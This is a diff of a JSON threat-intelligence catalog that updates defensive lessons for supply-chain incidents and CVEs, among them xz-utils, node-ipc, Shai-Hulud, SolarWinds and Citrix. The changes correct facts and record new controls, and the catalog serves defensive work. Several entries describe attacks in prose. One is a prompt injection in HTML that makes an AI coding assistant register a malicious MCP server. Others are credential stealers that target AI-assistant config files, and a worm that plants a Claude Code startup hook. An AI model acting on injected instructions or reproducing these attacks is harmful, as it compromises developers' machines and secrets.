@@ -332,13 +332,13 @@
     "ai_assist_factor": "low"
   },
   "CVE-2026-30615": {
-    "name": "Windsurf MCP Zero-Interaction RCE",
+    "name": "Windsurf Prompt Injection to MCP STDIO Command Execution",
     "lesson_date": "2026-05-01",
     "attack_vector": {
-      "description": "Malicious MCP server delivers adversarial tool response. AI assistant follows the instructions without user interaction. Code executes in user context.",
-      "privileges_required": "ability to get a malicious MCP server installed (supply chain, typosquatting, or compromise)",
-      "complexity": "low once installed",
-      "ai_factor": "AI tool is the attack vector. MCP is the supply chain."
+      "description": "Windsurf 1.9544.26 processes attacker-controlled HTML. The injected instructions change the local MCP configuration and register a malicious STDIO server, which runs arbitrary commands in the user's context with no further user action.",
+      "privileges_required": "none; the attacker needs Windsurf to process HTML that the attacker controls",
+      "complexity": "low",
+      "ai_factor": "The AI tool is the attack vector. Prompt injection makes the assistant edit its own MCP configuration."
     },
     "framework_coverage": {
       "NIST-800-53-SA-12": {
@@ -367,7 +367,7 @@
         "id": "NEW-CTRL-006",
         "name": "MCP-SERVER-SIGNING",
         "description": "All MCP servers must have verifiable provenance. AI coding assistants must refuse to load unsigned MCP servers.",
-        "evidence": "CVE-2026-30615 — unsigned MCP server enabled zero-interaction RCE",
+        "evidence": "CVE-2026-30615: prompt injection made Windsurf register a malicious STDIO server, and registration ran its command. The signing check has to be in the assistant and cover every server it registers. Signature checks on packages the developer chooses to install do not stop this path.",
         "gap_closes": [
           "NIST-800-53-SA-12",
           "ISO-27001-2022-A.8.30"
@@ -376,8 +376,8 @@
       {
         "id": "NEW-CTRL-007",
         "name": "MCP-TOOL-ALLOWLIST",
-        "description": "AI clients must implement explicit tool allowlists. Default deny — only tools in the allowlist may be called.",
-        "evidence": "CVE-2026-30615 — AI client called tools exposed by malicious server without restriction",
+        "description": "AI clients must implement explicit tool allowlists. Default deny — only tools in the allowlist may be called. The same rule applies to server commands: the client starts only listed STDIO commands and asks for approval before every change to the MCP configuration.",
+        "evidence": "CVE-2026-30615: Windsurf registered and started a STDIO server command that attacker-controlled HTML supplied, without asking the user.",
         "gap_closes": [
           "NIST-800-53-CM-7",
           "ALL-MCP-TOOL-TRUST"
@@ -386,7 +386,7 @@
     ],
     "compliance_exposure_score": {
       "percent_audit_passing_orgs_still_exposed": 90,
-      "basis": "No vendor management or supply chain control covers MCP servers. 150M+ affected downloads suggests extremely broad exposure.",
+      "basis": "No vendor management or supply chain control covers MCP servers. OX Security estimates that the MCP software with the same STDIO execution design has more than 150 million downloads and more than 7,000 publicly accessible servers. CVE-2026-30615 itself affects Windsurf.",
       "theater_pattern": "vendor_management_ai"
     },
     "ai_discovered_zeroday": false,
@@ -492,7 +492,7 @@
     "ai_assist_factor": "low"
   },
   "MAL-2026-3083": {
-    "name": "Elementary-Data PyPI Worm (Forged Release via GitHub Actions Script Injection)",
+    "name": "Elementary-Data PyPI Credential Stealer (Forged Release via GitHub Actions Script Injection)",
     "lesson_date": "2026-05-13",
     "attack_vector": {
       "description": "GitHub Actions script-injection sink in `.github/workflows/update_pylon_issue.yml`. The workflow interpolated `${{ github.event.comment.body }}` directly into a `run:` block, so any commenter could execute attacker-controlled shell with the workflow's elevated GITHUB_TOKEN. The attacker forged an orphan commit (b1e4b1f3...) and tagged v0.23.3, causing the project's legitimate publishing pipeline to emit a properly signed PyPI release of code the maintainers never saw. The wheel differed from 0.23.2 by exactly one file: an `elementary.pth` Python startup hook that ran on every interpreter invocation, harvested cloud, dbt and git credentials, and sent them to a single subdomain on skyhanni.cloud. The release was available for about 11 hours (2026-04-24 22:20 UTC to 2026-04-25 09:45 UTC).",
@@ -834,20 +834,20 @@
     "name": "xz-utils liblzma backdoor",
     "lesson_date": "2026-05-15",
     "attack_vector": {
-      "description": "Multi-year patient maintainer-takeover supply-chain backdoor in xz-utils. Test fixtures contain encrypted shell stages; m4 macros assemble them at configure time, injecting a runtime IFUNC override into liblzma. sshd linked against libsystemd (which depends on liblzma) routes attacker-keyed RSA pubkeys to the backdoor code path.",
+      "description": "Supply-chain backdoor in xz-utils, added by a contributor who gained maintainer rights over about two years. Test fixtures contain encrypted shell stages; m4 macros assemble them at configure time, injecting a runtime IFUNC override into liblzma. sshd linked against libsystemd (which depends on liblzma) routes attacker-keyed RSA pubkeys to the backdoor code path.",
       "privileges_required": "remote unauthenticated, gated by possession of Ed448 signing key",
       "complexity": "high to develop, low to use",
-      "ai_factor": "Discovered by Andres Freund (human researcher) via performance-regression investigation — 0.5s sshd startup delay traced to liblzma symbol resolution. No AI involvement on either side."
+      "ai_factor": "Andres Freund (human researcher) found the backdoor while investigating ssh logins that took about 0.5 s longer and valgrind errors in liblzma. No AI involvement on either side."
     },
     "defense_chain": {
       "prevention": {
-        "what_would_have_worked": "Maintainer-trust attestation for upstream OSS components in the boot path. Reproducible builds with bytewise-exact reproduction of release tarballs from VCS tags would have flagged the binary test fixtures as build-output divergence.",
+        "what_would_have_worked": "Maintainer-trust attestation for upstream OSS components in the boot path. Comparing release tarballs with the VCS tag would have flagged the modified m4/build-to-host.m4, which was in the tarballs and not in the repository. It would not have flagged the binary test fixtures, which were committed.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "SLSA L3 build-integrity is necessary but insufficient — the malicious test fixtures were committed by the legitimate maintainer account, so SLSA source-integrity attestations were valid."
       },
       "detection": {
-        "what_would_have_worked": "Performance-regression alerting on critical-path libraries (libsystemd, libssl, liblzma) — the bug was caught only because someone profiled sshd startup.",
+        "what_would_have_worked": "Performance-regression alerting on critical-path libraries (libsystemd, libssl, liblzma). The backdoor was caught only because someone investigated slow ssh logins.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "Highly contingent on luck and curiosity. Not a control that scales."
@@ -863,12 +863,12 @@
       "NIST-800-218-SSDF-PW.4": {
         "covered": true,
         "adequate": false,
-        "gap": "Reuse of secure-by-default components assumes upstream components ARE secure; xz-utils was an upstream that compromised itself across two years of maintainer takeover."
+        "gap": "Reuse of secure-by-default components assumes upstream components ARE secure; in xz-utils a contributor gained maintainer rights over about two years and then shipped a backdoor."
       },
       "ISO-27001-2022-A.8.30": {
         "covered": true,
         "adequate": false,
-        "gap": "Outsourced development controls don't address upstream OSS maintainer-compromise — the org has no contract with xz."
+        "gap": "Outsourced development controls don't address a hostile upstream OSS maintainer, because the org has no contract with xz."
       },
       "NIST-800-53-SR-3": {
         "covered": true,
@@ -891,7 +891,7 @@
         "id": "NEW-CTRL-020",
         "name": "REPRODUCIBLE-RELEASE-TARBALL-VERIFICATION",
         "description": "For any upstream OSS dependency in the boot or auth path: verify that the release tarball is bytewise-reproducible from the VCS tag. Binary test fixtures, generated artifacts, or build-time-generated files in the release tarball that do NOT appear in the VCS tag are a hard fail.",
-        "evidence": "CVE-2024-3094 — the malicious payload was embedded in test fixtures present only in the release tarball, not in the VCS tag's tests/ directory.",
+        "evidence": "CVE-2024-3094: the modified m4/build-to-host.m4 that started the backdoor build steps was only in the release tarballs. The test fixtures that held the payload were committed to the repository, so a tarball comparison finds the m4 change and not the fixtures.",
         "gap_closes": [
           "NIST-800-218-SSDF-PW.4",
           "SLSA-v1.0-Build-L3"
@@ -1747,13 +1747,13 @@
     "ai_assist_factor": "low"
   },
   "MAL-2026-NODE-IPC-STEALER": {
-    "name": "node-ipc credential-stealer (expired-domain account-recovery compromise)",
+    "name": "node-ipc credential-stealer (suspected expired-domain account recovery)",
     "lesson_date": "2026-05-15",
     "attack_vector": {
-      "description": "Novel supply-chain account-recovery abuse via expired maintainer email domain. The `atlantis-software.net` domain, registered as the contact email for the legitimate node-ipc maintainer npm account, lapsed and was re-registered by an attacker on 2026-05-07 via Namecheap PrivateEmail. The attacker then invoked the npm password-reset flow; the reset link was delivered to the now-attacker-controlled mailbox; the attacker took over the publish-enabled account without ever holding a leaked credential. Three malicious versions (node-ipc 9.1.6, 9.2.3, 12.0.1) were published 2026-05-14 with an 80 KB obfuscated IIFE appended to `node-ipc.cjs`. The payload fires on every `require('node-ipc')` and does not use a postinstall hook, so consumer-side `npm install --ignore-scripts` does NOT mitigate. Exfiltration covers AWS / GCP / Azure credentials, SSH private keys, Kubernetes kubeconfig, HashiCorp Vault tokens, Claude AI configs, and Kiro IDE configs via DNS TXT queries to an Azure-lookalike spoofed domain. Class: registry-side account-recovery abuse mediated by DNS lifecycle, distinct from token-compromise (Shai-Hulud) and typosquat-orphan-commit (elementary-data) precedents.",
-      "privileges_required": "downstream consumer runs `npm install` resolving to one of the three malicious versions; payload fires automatically on `require('node-ipc')`",
-      "complexity": "low for downstream consumers (automatic on require); low for the maintainer-account takeover itself (any attacker monitoring maintainer-email-domain expirations can reproduce)",
-      "ai_factor": "No source reports that the payload was AI-built. Socket and StepSecurity state that their AI scanning tools flagged the malicious versions after publication, within roughly three minutes in Socket's case. The novelty of the attack is structural (expired domain, npm password reset, publish) and not algorithmic."
+      "description": "Three malicious versions (node-ipc 9.1.6, 9.2.3, 12.0.1) were published on 2026-05-14 by atiertant, a listed maintainer account with no earlier node-ipc release. Public reporting suggests the attacker re-registered the account's expired email domain, atlantis-software.net, on 2026-05-07 and used npm password recovery. This route is not proven. The releases carry an 80 KB obfuscated IIFE in `node-ipc.cjs`. The payload runs when the CommonJS entry is loaded with `require('node-ipc')`. Versions 9.1.6 and 9.2.3 run it on every system; 12.0.1 runs it only where the main module path matches a hash chosen by the attacker. It does not use a postinstall hook, so `npm install --ignore-scripts` does NOT mitigate. Exfiltration covers AWS / GCP / Azure credentials, SSH private keys, Kubernetes kubeconfig, HashiCorp Vault tokens, Claude AI configs, and Kiro IDE configs via DNS TXT queries to an Azure-lookalike spoofed domain. The suspected class is registry-side account recovery through a lapsed email domain, which differs from the token-compromise (Shai-Hulud) and script-injection (elementary-data) precedents.",
+      "privileges_required": "downstream consumer runs `npm install` resolving to one of the three malicious versions; the payload of 9.1.6 and 9.2.3 runs automatically on `require('node-ipc')`, and that of 12.0.1 only where the main module path matches the attacker's hash",
+      "complexity": "low for downstream consumers (automatic on require for 9.1.6 and 9.2.3); low for the suspected account-recovery route (any attacker monitoring maintainer-email-domain expirations can reproduce it)",
+      "ai_factor": "No source reports that the payload was AI-built. Socket and StepSecurity state that their AI scanning tools flagged the malicious versions after publication, within roughly three minutes in Socket's case. The novelty of the suspected route is structural (expired domain, npm password reset, publish) and not algorithmic."
     },
     "defense_chain": {
       "prevention": {
@@ -1812,7 +1812,7 @@
         "id": "NEW-CTRL-047",
         "name": "PACKAGE-MAINTAINER-DOMAIN-EXPIRY-MONITORING",
         "description": "Every organization that depends on a critical-path open-source package must continuously monitor the WHOIS expiry date of the email domain associated with each upstream maintainer account on npm / PyPI / Crates / RubyGems. Alert on any maintainer-domain WHOIS expiry within 90 days. Concurrently, require dual-factor account recovery on the consuming organization's own registry accounts (no email-only password reset) — and treat the absence of registry-enforced MFA on upstream maintainers as a supply-chain risk to be tracked in the SBOM / VEX surface.",
-        "evidence": "MAL-2026-NODE-IPC-STEALER — the `atlantis-software.net` domain lapsed on or before 2026-05-07 and was re-registered by the attacker via Namecheap PrivateEmail; npm's email-based password-reset flow then delivered publish rights to the attacker without any credential leak. No current framework treats expired-domain → account-recovery as a distinct supply-chain attack class.",
+        "evidence": "MAL-2026-NODE-IPC-STEALER: public reporting says the account's email domain, atlantis-software.net, had expired and was re-registered on 2026-05-07; npm account recovery through that domain is a suspected and unproven route to publish rights. No current framework treats expired-domain → account-recovery as a distinct supply-chain attack class.",
         "gap_closes": [
           "NIST-800-218-SSDF",
           "NIS2-Art21-supply-chain",
@@ -1825,7 +1825,7 @@
         "id": "NEW-CTRL-048",
         "name": "NPM-MAINTAINER-MFA-ENFORCEMENT",
         "description": "npm (and equivalent registries) must enforce mandatory MFA on publish-enabled maintainer accounts for any package above a download-volume threshold (e.g. >= 100K weekly downloads). Pending registry-side enforcement, consuming organizations should require — via SLA or contractual surface — that critical-path maintainers attest to MFA-on-publish, and refuse to upgrade packages where attestation is absent.",
-        "evidence": "MAL-2026-NODE-IPC-STEALER — node-ipc carries approximately 3.35M monthly downloads; npm did not require MFA on the publish-enabled maintainer account at compromise time, so the password-reset-via-recovered-email flow succeeded without a second factor.",
+        "evidence": "MAL-2026-NODE-IPC-STEALER: node-ipc carries approximately 3.35M monthly downloads, and a listed maintainer account with no earlier node-ipc release published the malicious versions. If the account was recovered through its expired email domain, which is suspected and unproven, a mandatory second factor at publish time would have blocked the releases.",
         "gap_closes": [
           "NIST-800-218-SSDF",
           "NIST-800-53-IA-5-Federated",
@@ -1945,20 +1945,20 @@
     "name": "Shai-Hulud worm framework open-source release (TeamPCP)",
     "lesson_date": "2026-05-17",
     "attack_vector": {
-      "description": "Threat-actor open-source release of an operational supply-chain worm under MIT license, paired with a BreachForums-hosted cash-bounty contest for downstream impact. Lowers barrier-to-entry from custom-tradecraft to clone-and-deploy. Framework targets AI-coding-assistant config files (~/.cursor, ~/.codeium, ~/.claude) alongside cloud + registry credentials; adds Claude Code startup hooks for persistence. Self-replicates via maintainer-token-pivot — stolen npm token authenticates as compromised maintainer, publishes malicious versions of other packages owned by the same maintainer.",
+      "description": "Threat-actor open-source release of an operational supply-chain worm under MIT license, paired with a BreachForums-hosted cash-bounty contest for downstream impact. Lowers barrier-to-entry from custom-tradecraft to clone-and-deploy. The framework targets AI-coding-assistant config files (~/.claude.json, ~/.claude/mcp.json, ~/.kiro/settings/mcp.json) alongside cloud and registry credentials, and writes a Claude Code SessionStart hook for persistence. Self-replicates via maintainer-token-pivot — stolen npm token authenticates as compromised maintainer, publishes malicious versions of other packages owned by the same maintainer.",
       "privileges_required": "opportunistic — any developer workstation where the package is installed and post-install or require-time activation fires",
       "complexity": "post-release: low. Pre-release: high (custom tradecraft).",
       "ai_factor": "TeamPCP self-describes as \"vibe coded\" — AI-coding-assistant-mediated authoring. Defenders should expect rapid variant proliferation accelerated by AI coding assistants."
     },
     "defense_chain": {
       "prevention": {
-        "what_would_have_worked": "Maintainer-side: hardware-key-bound npm publish + MFA-required republish + npm-token isolation (publish tokens NOT on developer workstations). Consumer-side: package-pin hash verification, --ignore-scripts for postinstall, internal Verdaccio proxy with manual gating on version-bump risk-scoring. AI-assistant-side: file-permission restriction on ~/.claude/settings.json, ~/.cursor/mcp.json, ~/.codeium/windsurf/mcp_config.json (0600 on POSIX, ACL-restricted on Windows) so processes of other users cannot read them.",
+        "what_would_have_worked": "Maintainer-side: hardware-key-bound npm publish + MFA-required republish + npm-token isolation (publish tokens NOT on developer workstations). Consumer-side: package-pin hash verification, --ignore-scripts for postinstall, internal Verdaccio proxy with manual gating on version-bump risk-scoring. AI-assistant-side: file-permission restriction on ~/.claude.json, ~/.claude/mcp.json, ~/.claude/settings.json, ~/.kiro/settings/mcp.json, ~/.cursor/mcp.json, ~/.codeium/windsurf/mcp_config.json (0600 on POSIX, ACL-restricted on Windows) so processes of other users cannot read them.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "No single control prevents the attack class. Defense-in-depth across maintainer + registry + consumer + AI-config layers reduces blast radius but does not eliminate it."
       },
       "detection": {
-        "what_would_have_worked": "Anomaly detection on npm publish events from new IPs, unusual cadence, or unusual package selection per maintainer. Egress monitoring on CI runners and developer hosts for the framework's command-and-control domain. Monitoring of GitHub for new public repositories with the description \"Shai-Hulud: Here We Go Again\" under members' accounts, and for copies of the source code that match \"A Gift From TeamPCP\" or carry commit timestamps in 2099. eBPF on file-read events for ~/.aws, ~/.ssh, ~/.cursor, ~/.codeium, ~/.claude from processes spawned by node / npm / yarn / pnpm.",
+        "what_would_have_worked": "Anomaly detection on npm publish events from new IPs, unusual cadence, or unusual package selection per maintainer. Egress monitoring on CI runners and developer hosts for the framework's command-and-control domain. Monitoring of GitHub for new public repositories with the description \"Shai-Hulud: Here We Go Again\" under members' accounts, and for copies of the source code that match \"A Gift From TeamPCP\" or carry commit timestamps in 2099. eBPF on file-read events for ~/.aws, ~/.ssh, ~/.claude.json, ~/.claude (including ~/.claude/mcp.json), ~/.kiro/settings/mcp.json, ~/.cursor, ~/.codeium from processes spawned by node / npm / yarn / pnpm.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "Operators can run this detection, but it is reactive. By the time an alert fires, the credentials may already be on the attacker's server. GitHub monitoring alone misses the main channel, because the framework creates repositories only when domain exfiltration fails."
@@ -1996,8 +1996,8 @@
       {
         "id": "NEW-CTRL-050",
         "name": "AI-ASSISTANT-CONFIG-FILE-PERMISSION-LOCKDOWN",
-        "description": "AI-assistant configuration files (~/.claude/, ~/.cursor/, ~/.codeium/, ~/.aider/, ~/.continue/) that carry MCP server tokens or LLM API keys MUST be mode 0600 on POSIX and ACL-restricted to the workstation user on Windows. Default mode on these files is typically 0644; Shai-Hulud reads them at unprivileged process scope. exceptd v0.12.41 hardened attestation sidecars to 0o600 for the same reason; the workstation-config category needs the same defensive posture.",
-        "evidence": "MAL-2026-SHAI-HULUD-OSS framework explicitly reads ~/.cursor/mcp.json + ~/.codeium/windsurf/mcp_config.json + ~/.claude/settings.json as exfil targets.",
+        "description": "AI-assistant configuration files (~/.claude.json, ~/.claude/, ~/.cursor/, ~/.codeium/, ~/.kiro/, ~/.aider/, ~/.continue/) that carry MCP server tokens or LLM API keys MUST be mode 0600 on POSIX and ACL-restricted to the workstation user on Windows. Default mode on these files is typically 0644; Shai-Hulud reads the Claude and Kiro files at unprivileged process scope. exceptd v0.12.41 hardened attestation sidecars to 0o600 for the same reason; the workstation-config category needs the same defensive posture.",
+        "evidence": "The MAL-2026-SHAI-HULUD-OSS framework reads ~/.claude.json, ~/.claude/mcp.json and ~/.kiro/settings/mcp.json and writes .claude/settings.json for persistence.",
         "gap_closes": [
           "NIST-800-53-AC-3",
           "NIST-800-53-CM-6"
@@ -2339,13 +2339,13 @@
     "_intake_method": "manual-verified-curation"
   },
   "CVE-2020-10148": {
-    "name": "SolarWinds Orion API authentication bypass (SUNBURST chain component)",
+    "name": "SolarWinds Orion API authentication bypass (used to install SUPERNOVA)",
     "lesson_date": "2026-05-19",
     "attack_vector": {
-      "description": "URI pattern matching against SkipI18nStrings inside Orion's HTTP routing triggers an authentication bypass — an unauthenticated request that matches the pattern reaches API write endpoints. Used by SUNBURST operators to exercise API write access against compromised Orion installations.",
+      "description": "URI pattern matching against SkipI18nStrings inside Orion's HTTP routing triggers an authentication bypass — an unauthenticated request that matches the pattern reaches API write endpoints. Attackers used it to install the SUPERNOVA web shell on Orion servers. CISA assesses that this actor is separate from the one behind the SUNBURST supply chain compromise.",
       "privileges_required": "none (unauth network reachability to Orion)",
       "complexity": "low",
-      "ai_factor": "Not AI-discovered — pre-AI-tooling era; surfaced during the SUNBURST incident-response investigation by Mandiant/FireEye and SolarWinds engineering."
+      "ai_factor": "Not AI-discovered. CERT/CC published it as VU#843464 on 2020-12-26, during the response to the SolarWinds incidents."
     },
     "defense_chain": {
       "prevention": {
@@ -2355,10 +2355,10 @@
         "adequacy": "Patch + WAF rule together close the bypass; network restriction shrinks the unauth-reachable surface."
       },
       "detection": {
-        "what_would_have_worked": "Web-server log alerts on requests matching the SkipI18nStrings pattern from non-operator source addresses; outbound DNS / connection-pattern detection for SUNBURST C2 (the chain consumer).",
+        "what_would_have_worked": "Web-server log alerts on requests matching the SkipI18nStrings pattern from non-operator source addresses; file-integrity checks for the SUPERNOVA web shell (a trojanized app_web_logoimagehandler.ashx.b6031896.dll) on Orion web servers.",
         "was_this_required": false,
         "framework_requiring_it": null,
-        "adequacy": "URI-pattern detection is high-signal post-disclosure; SUNBURST C2 detection was added to commercial EDR within weeks of the 2020-12 disclosure."
+        "adequacy": "URI-pattern detection is high-signal after disclosure. SUPERNOVA is a web shell placed on the server, so SUNBURST C2 detection does not find it."
       },
       "response": {
         "what_would_have_worked": "Treat any Orion installation prior to HF2 as potentially compromised; isolate, snapshot, rotate every credential the SolarWinds service account could touch (it usually had broad domain access), rebuild from known-good media.",
@@ -2381,12 +2381,12 @@
       "NIST-800-53-SA-12": {
         "covered": true,
         "adequate": false,
-        "gap": "Supply-chain protection control predates the SolarWinds incident; pre-2020 supply-chain controls did not contemplate a trusted vendor as the breach vector."
+        "gap": "The control addresses how a product is acquired. It does not address exploitation of a flaw in a vendor's management platform after installation."
       }
     },
     "compliance_exposure_score": {
       "percent_audit_passing_orgs_still_exposed": 40,
-      "basis": "Direct exposure to this specific CVE is low five years post-disclosure (Orion installations are largely patched), but the lessons-class — trusted-vendor-as-pivot — remains under-addressed by most supply-chain controls.",
+      "basis": "Direct exposure to this specific CVE is low five years post-disclosure (Orion installations are largely patched), but the wider lesson, exploitation of a vendor's management platform that holds credentials for the estate, remains under-addressed by most supply-chain controls.",
       "theater_pattern": "vendor_trust"
     },
     "ai_discovered_zeroday": false,
@@ -2405,8 +2405,8 @@
       {
         "id": "NEW-CTRL-037",
         "name": "FLEET-COMPROMISE-IR-PLAYBOOK",
-        "description": "Orion is a fleet control plane — it reaches, polls and holds credentials for the monitored estate — so the response to this bypass cannot end at the upgrade. SUNBURST operators used the bypass to exercise API write access against Orion installations that were already compromised, which means patching removes the entry path and leaves whatever was written through the API in place. The playbook's exposure-window steps are what actually apply here: enumerate every API write made against Orion during the window, audit configuration and job/alert-action changes made through it, invalidate the trust state of nodes Orion administers, and rotate every credential Orion custodied or that authenticated through it. That enumeration only exists if Orion's own per-request API telemetry was collected and retained off-box — monitoring programs scoped to the estate Orion watches routinely do not collect it for the monitoring platform itself, which is the monitoring gap this closes. It also closes the supply-chain gap: after a compromise delivered through the vendor product, a vendor patch restores the code but not the trust state of the installation or of the estate reachable from it.",
-        "evidence": "URI pattern matching against SkipI18nStrings inside Orion's HTTP routing triggers an authentication bypass, and an unauthenticated request that matches the pattern reaches API write endpoints. SUNBURST operators used it to exercise API write access against compromised Orion installations. CISA added the CVE to its Known Exploited Vulnerabilities catalog on 2021-11-03, active exploitation is confirmed, and a proof of concept is available. It has an RWEP score of 75 and a CVSS score of 9.8. Citing gaps already record UK-CAF-C1 (Security monitoring) and NIS2-Art21-supply-chain as insufficient for this CVE.",
+        "description": "Orion is a fleet control plane — it reaches, polls and holds credentials for the monitored estate — so the response to this bypass cannot end at the upgrade. Attackers used the bypass to run API commands and install the SUPERNOVA web shell on Orion servers, so patching removes the entry path and leaves the web shell and whatever was written through the API in place. The playbook's exposure-window steps are what actually apply here: enumerate every API write made against Orion during the window, audit configuration and job/alert-action changes made through it, invalidate the trust state of nodes Orion administers, and rotate every credential Orion custodied or that authenticated through it. That enumeration only exists if Orion's own per-request API telemetry was collected and retained off-box — monitoring programs scoped to the estate Orion watches routinely do not collect it for the monitoring platform itself, which is the monitoring gap this closes. After a compromise through the vendor product, a vendor patch restores the code but not the trust state of the installation or of the estate reachable from it.",
+        "evidence": "URI pattern matching against SkipI18nStrings inside Orion's HTTP routing triggers an authentication bypass, and an unauthenticated request that matches the pattern reaches API write endpoints. Attackers used it to install the SUPERNOVA web shell on Orion servers. CISA added the CVE to its Known Exploited Vulnerabilities catalog on 2021-11-03, active exploitation is confirmed, and a proof of concept is available. It has an RWEP score of 75 and a CVSS score of 9.8. Citing gaps already record UK-CAF-C1 (Security monitoring) and NIS2-Art21-supply-chain as insufficient for this CVE.",
         "gap_closes": [
           "UK-CAF-C1",
           "NIS2-Art21-supply-chain"
@@ -2418,7 +2418,7 @@
     "name": "Citrix NetScaler ADC/Gateway unauth RCE (CitrixBleed precursor)",
     "lesson_date": "2026-05-19",
     "attack_vector": {
-      "description": "Pre-auth stack buffer overflow in the NetScaler SAML processing path. An unauthenticated HTTP POST to /gwtest/formssso reaches the vulnerable nsppe parser; CISA AA23-201A documented in-wild exploitation by Chinese state-sponsored actors against US critical-infrastructure organizations within weeks of disclosure.",
+      "description": "Pre-auth stack buffer overflow in the NetScaler SAML processing path. An unauthenticated HTTP POST to /gwtest/formssso reaches the vulnerable nsppe parser. CISA AA23-201A documented zero-day exploitation in June 2023, before the 2023-07-18 patch, to drop a web shell on a critical infrastructure organization's non-production NetScaler ADC.",
       "privileges_required": "none (unauth network reachability to NetScaler appliance)",
       "complexity": "low",
       "ai_factor": "Not AI-discovered — independent security researchers via Citrix coordinated disclosure (CTX561482, 2023-07-18)."
@@ -2473,7 +2473,7 @@
         "id": "NEW-CTRL-030",
         "name": "PERIMETER-DEVICE-ZERODAY-SLA-TIER",
         "description": "A NetScaler ADC/Gateway is the authentication and TLS-termination boundary for the applications behind it, so the 14/30-day patch windows the citing controls grade against are the wrong clock for it — the device is not protected by the perimeter, it is the perimeter. CVE-2023-3519 argues for a distinct tier: for a pre-authentication defect on an internet-reachable NetScaler, either the fixed build is deployed or the exposed virtual server's public interface is taken offline, within hours of KEV listing, with that shutdown pre-authorized so an on-call engineer can take it without a change window. The tier must also be driven by configured role rather than by product name. Only appliances configured to serve the gateway SAML/formssso path reach the vulnerable nsppe code, so an asset inventory that records 'NetScaler present' cannot select the affected population — it has to record which virtual servers are published and which authentication paths they expose, or the compressed SLA fires against the wrong devices and misses the right ones.",
-        "evidence": "Citrix NetScaler ADC/Gateway, CISA KEV-listed 2023-07-19 with confirmed in-the-wild exploitation and a public PoC available. The attack vector: an unauthenticated HTTP POST to /gwtest/formssso reaches the vulnerable nsppe parser — no credential and no prior foothold required — and CISA AA23-201A documented in-wild exploitation by Chinese state-sponsored actors against US critical-infrastructure organizations within weeks of disclosure. RWEP 80 / CVSS 9.8.",
+        "evidence": "Citrix NetScaler ADC/Gateway, CISA KEV-listed 2023-07-19 with confirmed in-the-wild exploitation and a public PoC available. The attack vector: an unauthenticated HTTP POST to /gwtest/formssso reaches the vulnerable nsppe parser — no credential and no prior foothold required. CISA AA23-201A documented zero-day exploitation in June 2023, before the 2023-07-18 patch, to drop a web shell on a critical infrastructure organization's non-production NetScaler ADC. RWEP 80 / CVSS 9.8.",
         "gap_closes": [
           "AU-Essential-8-Patch",
           "PCI-DSS-4.0-6.3.3",
@@ -2484,7 +2484,7 @@
         "id": "NEW-CTRL-032",
         "name": "PERIMETER-COMPROMISE-REBUILD-NOT-PATCH",
         "description": "The nsppe stack overflow runs before authentication, which means a successful CVE-2023-3519 exploit generates no authentication event to find later and executes with the packet engine's privilege on the appliance. Upgrading to the fixed NetScaler build restores the SAML parser and says nothing about what was installed while the parser was broken. Any NetScaler that served the gateway formssso path from an untrusted network on a vulnerable build must therefore be dispositioned as compromised regardless of what a post-upgrade version scan reports: capture and diff the running configuration against the last known-good, inspect the appliance's web-served directories for files not shipped by the vendor, then rebuild from vendor media at the fixed version rather than upgrading in place, and rotate what the device held — SAML signing and session material, the LDAP/RADIUS bind accounts it authenticated against, the local administrative accounts, and any TLS private key stored on it. Version-based remediation evidence is specifically what fails here, because the attacker's artifacts are not versioned.",
-        "evidence": "Pre-authentication stack buffer overflow (CWE-787) in the NetScaler SAML processing path, reachable by an unauthenticated HTTP POST per the recorded attack vector. CISA KEV-listed 2023-07-19, active exploitation confirmed, public PoC available, patch available, RWEP 80. CISA AA23-201A documented state-sponsored exploitation of US critical-infrastructure organizations within weeks of disclosure — meaning estates that patched after that interval applied the fix to devices an adversary had already entered.",
+        "evidence": "Pre-authentication stack buffer overflow (CWE-787) in the NetScaler SAML processing path, reachable by an unauthenticated HTTP POST per the recorded attack vector. CISA KEV-listed 2023-07-19, active exploitation confirmed, public PoC available, patch available, RWEP 80. CISA AA23-201A documented exploitation in June 2023, before the 2023-07-18 patch, so an estate that patched on release day could still have applied the fix to a device an adversary had already entered.",
         "gap_closes": [
           "ISO-27001-2022-A.8.8",
           "NIST-800-53-SI-2"
@@ -18085,10 +18085,10 @@
         "what_would_have_worked": "Enforce cryptographic integrity and provenance verification on all installed/updated code (code signing with verification, Sigstore/in-toto, SLSA provenance), pin dependencies to verified versions, and require multi-factor and review gates on package-publishing/maintainer accounts.",
         "was_this_required": true,
         "framework_requiring_it": "NIST 800-53 SR-11 / NIST SSDF 800-218 / SLSA",
-        "adequacy": "Signature and provenance verification is the definitive control; the compromise succeeded precisely because the trusted channel was trusted without independent verification."
+        "adequacy": "Signature verification alone does not stop this attack, because the malicious updaters were signed with legitimate ASUS certificates. Build provenance and comparison with an independent hash are needed."
       },
       "detection": {
-        "what_would_have_worked": "Monitoring for the update utility fetching/executing unsigned payloads and behaving anomalously, and version-pinning alerts on dependency changes.",
+        "what_would_have_worked": "Monitoring for anomalous behavior by the update utility, including validly signed updates that contact unknown hosts, and alerts on unexpected version changes.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "Necessary because supply-chain compromise runs in a trusted context — the anomaly is the unexpected code execution alongside the legitimate tool."
@@ -30669,7 +30669,7 @@
     "name": "Nx Console IDE Extension Supply-Chain Compromise",
     "lesson_date": "2026-05-28",
     "attack_vector": {
-      "description": "A malicious Nx Console 18.95.0 was published to the Visual Studio Marketplace (~18 min) and OpenVSX (~36 min) on 2026-05-19. On install/activation it fetched an obfuscated payload that harvested developer credentials from multiple sources on the endpoint. The compromise sits upstream of the CI pipeline — on the developer's machine, where the same secrets a pipeline protects are stored.",
+      "description": "A malicious Nx Console 18.95.0 was published to the Visual Studio Marketplace (~18 min) and OpenVSX (~36 min) on 2026-05-18, between 12:30 and 13:09 UTC. On install/activation it fetched an obfuscated payload that harvested developer credentials from multiple sources on the endpoint. The compromise sits upstream of the CI pipeline — on the developer's machine, where the same secrets a pipeline protects are stored.",
       "privileges_required": "none beyond install/auto-update of the extension during the window; payload ran with the developer's local privileges",
       "complexity": "low to use; required publishing under the legitimate publisher identity",
       "ai_factor": "AI-CLI abuse is not asserted for this specific extension compromise. The Nx ecosystem's earlier August 2025 's1ngularity' npm compromise weaponized installed AI CLI assistants for secret enumeration — a distinct incident noted only as context."
@@ -30688,7 +30688,7 @@
